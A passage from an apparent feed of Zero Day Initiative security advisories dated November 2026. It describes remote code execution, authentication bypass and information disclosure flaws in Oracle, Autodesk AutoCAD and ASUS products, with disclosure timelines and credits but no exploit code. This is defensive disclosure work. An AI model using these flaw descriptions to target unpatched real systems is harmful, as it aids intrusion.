+The specific flaw exists within the handling of authentication tokens. The issue results from the use of a hard-coded cryptographic key. An attacker can leverage this vulnerability to bypass authentication on the system.
+
+Additional Details
+
+ASUS has issued an update to correct this vulnerability. More details can be found at: https://www.asus.com/security-advisory/
+
+Disclosure Timeline
+
+2026-09-02 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1154: Oracle Outside In Technology PNG File Parsing Integer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1154/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Oracle Outside In Technology
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Oracle Outside In Technology. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of PNG files. The issue results from the lack of proper validation of user-supplied data, which can result in an integer overflow before allocating a buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cpuoct2026.html
+
+Disclosure Timeline
+
+2026-06-30 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Mat Powell of TrendAI Zero Day Initiative
+
+### [ZDI-26-1153: Oracle Outside In Technology BMP File Parsing Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1153/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Interaction with this library is required to exploit this vulnerability but attack vectors may vary depending on the implementation
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Oracle Outside In Technology. Interaction with this library is required to exploit this vulnerability but attack vectors may vary depending on the implementation.
+
+The specific flaw exists within the parsing of BMP files. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated object. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cpuoct2026.html
+
+Disclosure Timeline
+
+2026-06-10 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Mat Powell of TrendAI Zero Day Initiative
+
+### [ZDI-26-1152: Oracle Outside In Technology TIFF File Parsing Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1152/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Interaction with this library is required to exploit this vulnerability but attack vectors may vary depending on the implementation
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Oracle Outside In Technology. Interaction with this library is required to exploit this vulnerability but attack vectors may vary depending on the implementation.
+
+The specific flaw exists within the parsing of TIFF files. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated object. An attacker can leverage this vulnerability to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cpuoct2026.html
+
+Disclosure Timeline
+
+2026-06-10 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Mat Powell of TrendAI Zero Day Initiative
+
+### [ZDI-26-1151: Oracle Outside In Technology BMP File Parsing Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1151/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Interaction with this library is required to exploit this vulnerability but attack vectors may vary depending on the implementation
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Oracle Outside In Technology. Interaction with this library is required to exploit this vulnerability but attack vectors may vary depending on the implementation.
+
+The specific flaw exists within the parsing of BMP files. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated object. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cpuoct2026.html
+
+Disclosure Timeline
+
+2026-06-10 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Mat Powell of TrendAI Zero Day Initiative
+
+### [ZDI-26-1150: Oracle Outside In Technology XLSX File Parsing Stack-based Buffer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1150/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Interaction with this library is required to exploit this vulnerability but attack vectors may vary depending on the implementation
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Oracle Outside In Technology. Interaction with this library is required to exploit this vulnerability but attack vectors may vary depending on the implementation.
+
+The specific flaw exists within the parsing of XLSX files. The issue results from the lack of proper validation of the length of user-supplied data prior to copying it to a fixed-length stack-based buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cpuoct2026.html
+
+Disclosure Timeline
+
+2026-06-10 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Mat Powell of TrendAI Zero Day Initiative
+
+### [ZDI-26-1149: (Pwn2Own) Oracle Autonomous AI Database ORDS AutoUpgrade Servlet Command Injection Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1149/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Oracle Autonomous AI Database
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Oracle Autonomous AI Database. Although authentication is required to exploit this vulnerability, the existing authentication mechanism can be bypassed.
+
+The specific flaw exists within the AutoUpgrade servlet in Oracle REST Data Services. The issue results from the lack of proper validation of a configuration property before using it to construct an OS command. An attacker can leverage this in conjunction with other vulnerabilities to execute code in the context of the oracle service account.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cspunov2026.html
+
+Disclosure Timeline
+
+2026-10-26 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Nikolaos Mourousias (@deltaclock) of OtterSec
+
+### [ZDI-26-1148: Autodesk AutoCAD DWG File Parsing Integer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1148/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of DWG files. The issue results from the lack of proper validation of user-supplied data, which can result in an integer overflow before allocating a buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Autodesk has issued an update to correct this vulnerability. More details can be found at: https://www.autodesk.com/trust/security-advisories/adsk-sa-2026-0021
+
+Disclosure Timeline
+
+2026-10-01 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Brandon Evans of TrendAI Zero Day Initiative
+
+### [ZDI-26-1147: Autodesk AutoCAD DDS File Parsing Heap-based Buffer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1147/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of DDS files. The issue results from the lack of proper validation of the length of user-supplied data prior to copying it to a heap-based buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Autodesk has issued an update to correct this vulnerability. More details can be found at: https://www.autodesk.com/trust/security-advisories/adsk-sa-2026-0021
+
+Disclosure Timeline
+
+2026-09-03 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1146: Autodesk AutoCAD DWG File Parsing Heap-based Buffer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1146/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of DWG files. The issue results from the lack of proper validation of the length of user-supplied data prior to copying it to a heap-based buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Autodesk has issued an update to correct this vulnerability. More details can be found at: https://www.autodesk.com/trust/security-advisories/adsk-sa-2026-0021
+
+Disclosure Timeline
+
+2026-09-03 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1145: Autodesk AutoCAD DWF File Parsing Heap-based Buffer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1145/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of DWF files. The issue results from the lack of proper validation of the length of user-supplied data prior to copying it to a heap-based buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Autodesk has issued an update to correct this vulnerability. More details can be found at: https://www.autodesk.com/trust/security-advisories/adsk-sa-2026-0021
+
+Disclosure Timeline
+
+2026-09-03 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1144: Autodesk AutoCAD DGN File Parsing Heap-based Buffer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1144/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of DGN files. The issue results from the lack of proper validation of the length of user-supplied data prior to copying it to a heap-based buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Autodesk has issued an update to correct this vulnerability. More details can be found at: https://www.autodesk.com/trust/security-advisories/adsk-sa-2026-0021
+
+Disclosure Timeline
+
+2026-08-28 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1143: Oracle PeopleSoft PeopleSoftListeningConnector Server-Side Request Forgery Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1143/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to initiate arbitrary server-side requests on affected installations of Oracle PeopleSoft
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to initiate arbitrary server-side requests on affected installations of Oracle PeopleSoft. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the PeopleSoftListeningConnector class. The issue results from the lack of proper validation of a URI prior to accessing resources. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the service account.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cspunov2026.html
+
+Disclosure Timeline
+
+2026-06-16 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Lucas Miller of TrendAI Research
+
+### [ZDI-26-1142: Autodesk AutoCAD DXF File Parsing NTLM Response Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1142/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose NTLM responses on affected installations of Autodesk AutoCAD
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose NTLM responses on affected installations of Autodesk AutoCAD. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of DXF files. The issue results from the failure to apply a protection mechanism. An attacker can leverage this vulnerability to disclose NTLM responses in the context of the current user.
+
+Additional Details
+
+Autodesk has issued an update to correct this vulnerability. More details can be found at: https://www.autodesk.com/trust/security-advisories/adsk-sa-2026-0021
+
+Disclosure Timeline
+
+2026-08-21 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1141: Autodesk AutoCAD DXF File Parsing Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1141/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of DXF files. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated object. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Autodesk has issued an update to correct this vulnerability. More details can be found at: https://www.autodesk.com/trust/security-advisories/adsk-sa-2026-0021
+
+Disclosure Timeline
+
+2026-08-21 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1140: Autodesk AutoCAD IES File Parsing Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1140/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of IES files. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated object. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Autodesk has issued an update to correct this vulnerability. More details can be found at: https://www.autodesk.com/trust/security-advisories/adsk-sa-2026-0021
+
+Disclosure Timeline
+
+2026-08-21 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1139: (Pwn2Own) Oracle Autonomous AI Database ONNX Runtime GPT GreedySearch Type Confusion Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1139/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Oracle Autonomous AI Database
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Oracle Autonomous AI Database. Although authentication is required to exploit this vulnerability, the existing authentication mechanism can be bypassed.
+
+The specific flaw exists within the ONNX Runtime GPT GreedySearch decoder. The issue results from the lack of proper validation of user-supplied data, which can result in a type confusion condition. An attacker can leverage this vulnerability to execute code in the context of the oracle service account.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cspunov2026.html
+
+Disclosure Timeline
+
+2026-10-26 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Ikotas Labs, Inc.
+
+### [ZDI-26-1138: Autodesk AutoCAD AeciIb NTLM Response Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1138/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose NTLM responses on affected installations of Autodesk AutoCAD
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose NTLM responses on affected installations of Autodesk AutoCAD. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of raster image paths. The issue results from the failure to apply a protection mechanism. An attacker can leverage this vulnerability to disclose NTLM responses in the context of the current user.
+
+Additional Details
+
+Autodesk has issued an update to correct this vulnerability. More details can be found at: https://www.autodesk.com/trust/security-advisories/adsk-sa-2026-0021
+
+Disclosure Timeline
+
+2026-08-06 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1137: (Pwn2Own) Oracle Autonomous AI Database ONNX Runtime Tree Ensemble Use-After-Free Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1137/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Oracle Autonomous AI Database
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Oracle Autonomous AI Database. Although authentication is required to exploit this vulnerability, the existing authentication mechanism can be bypassed.
+
+The specific flaw exists within ONNX Runtime tree ensemble model initialization. The issue results from the lack of validating the existence of an object prior to performing operations on the object. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the oracle service account.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cspunov2026.html
+
+Disclosure Timeline
+
+2026-10-26 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Ikotas Labs, Inc.
+
+### [ZDI-26-1136: Autodesk AutoCAD AcPal NTLM Response Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1136/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose NTLM responses on affected installations of Autodesk AutoCAD
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose NTLM responses on affected installations of Autodesk AutoCAD. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of external reference paths. The issue results from the failure to apply a protection mechanism. An attacker can leverage this vulnerability to disclose NTLM responses in the context of the current user.
+
+Additional Details
+
+Autodesk has issued an update to correct this vulnerability. More details can be found at: https://www.autodesk.com/trust/security-advisories/adsk-sa-2026-0021
+
+Disclosure Timeline
+
+2026-08-06 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1135: (Pwn2Own) Oracle Autonomous AI Database APEX Integrity Check Interpretation Conflict Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1135/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to bypass form integrity controls on affected installations of Oracle Autonomous AI Database
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to bypass form integrity controls on affected installations of Oracle Autonomous AI Database. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the APEX form integrity verification framework. The issue results from an inconsistency in how data is normalized between verification and use. An attacker can leverage this in conjunction with other vulnerabilities to bypass authentication on the system.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cspunov2026.html
+
+Disclosure Timeline
+
+2026-10-26 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Ikotas Labs, Inc.
+
+### [ZDI-26-1134: Autodesk AutoCAD DWG File Data Link Exposed Dangerous Method Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1134/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of Data Link connections. The issue results from an exposed dangerous method. An attacker can leverage this vulnerability to execute code in the context of the current user.
+
+Additional Details
+
+Autodesk has issued an update to correct this vulnerability. More details can be found at: https://www.autodesk.com/trust/security-advisories/adsk-sa-2026-0021
+
+Disclosure Timeline
+
+2026-08-01 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1133: (Pwn2Own) Oracle Autonomous AI Database APEX Password Change Missing Authorization Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1133/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to bypass authorization checks on affected installations of Oracle Autonomous AI Database
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to bypass authorization checks on affected installations of Oracle Autonomous AI Database. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the APEX workspace administration password-change page. The issue results from incorrect authorization. An attacker can leverage this in conjunction with other vulnerabilities to bypass authentication on the system.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cspunov2026.html
+
+Disclosure Timeline
+
+2026-10-26 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Ikotas Labs, Inc.
+
+### [ZDI-26-1132: Autodesk AutoCAD DXF File Parsing _FldPtr Type Confusion Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1132/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of DXF files. The issue results from the lack of proper validation of user-supplied data, which can result in a type confusion condition. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Autodesk has issued an update to correct this vulnerability. More details can be found at: https://www.autodesk.com/trust/security-advisories/adsk-sa-2026-0021
+
+Disclosure Timeline
+
+2026-08-01 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1131: (Pwn2Own) Oracle Autonomous AI Database APEX Workspace Resolution Improper Handling of Exceptional Conditions Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1131/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to bypass a validation check on affected installations of Oracle Autonomous AI Database
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to bypass a validation check on affected installations of Oracle Autonomous AI Database. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the APEX workspace administration page's before-render processing. The issue results from the lack of proper handling of error conditions. An attacker can leverage this in conjunction with other vulnerabilities to bypass authentication on the system.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cspunov2026.html
+
+Disclosure Timeline
+
+2026-10-26 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Ikotas Labs, Inc.
+
+### [ZDI-26-1130: Autodesk AutoCAD DXF File Parsing Heap-based Buffer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1130/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk AutoCAD. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of DXF files. The issue results from the lack of proper validation of the length of user-supplied data prior to copying it to a fixed-length heap-based buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Autodesk has issued an update to correct this vulnerability. More details can be found at: https://www.autodesk.com/trust/security-advisories/adsk-sa-2026-0021
+
+Disclosure Timeline
+
+2026-07-22 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1129: (Pwn2Own) Oracle Autonomous AI Database APEX Password Change External Control of Critical State Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1129/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to tamper with session state on affected installations of Oracle Autonomous AI Database
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to tamper with session state on affected installations of Oracle Autonomous AI Database. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the APEX workspace administration password change page. The issue results from the lack of proper validation of externally supplied state data. An attacker can leverage this in conjunction with other vulnerabilities to bypass authentication on the system.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cspunov2026.html
+
+Disclosure Timeline
+
+2026-10-26 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Ikotas Labs, Inc.
+
+### [ZDI-26-1128: (Pwn2Own) Oracle Autonomous AI Database APEX Request Integrity Improper Verification of Cryptographic Signature Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1128/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to bypass URL integrity protections on affected installations of Oracle Autonomous AI Database
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to bypass URL integrity protections on affected installations of Oracle Autonomous AI Database. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the APEX request integrity framework. The issue results from the lack of proper verification of a cryptographic signature. An attacker can leverage this in conjunction with other vulnerabilities to bypass authentication on the system.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cspunov2026.html
+
+Disclosure Timeline
+
+2026-10-26 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Ikotas Labs, Inc.
+
+### [ZDI-26-1127: (Pwn2Own) Oracle Autonomous AI Database Export Directory Exposure of Resource to Wrong Sphere Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1127/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Oracle Autonomous AI Database
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Oracle Autonomous AI Database. Although authentication is required to exploit this vulnerability, the existing authentication mechanism can be bypassed.
+
+The specific flaw exists within the configuration of the DBMS_CLOUD_CONTAINER_ADMIN package. The issue results from the lack of proper validation of a user-supplied path prior to using it in file operations. An attacker can leverage this vulnerability to execute arbitrary code in the context of the oracle service account.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cspunov2026.html
+
+Disclosure Timeline
+
+2026-10-26 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Taisic Yun (@taisic_) of Xint (@xint_official)
+
+### [ZDI-26-1126: (Pwn2Own) Oracle Autonomous AI Database APEX Dynamic Execution Improper Authorization Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1126/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to escalate privileges on affected installations of Oracle Autonomous AI Database
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to escalate privileges on affected installations of Oracle Autonomous AI Database. Although authentication is required to exploit this vulnerability, the existing authentication mechanism can be bypassed.
+
+The specific flaw exists within the dynamic execution framework of Oracle APEX. The issue results from incorrect authorization. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of the ADMIN database user.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cspunov2026.html
+
+Disclosure Timeline
+
+2026-10-26 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
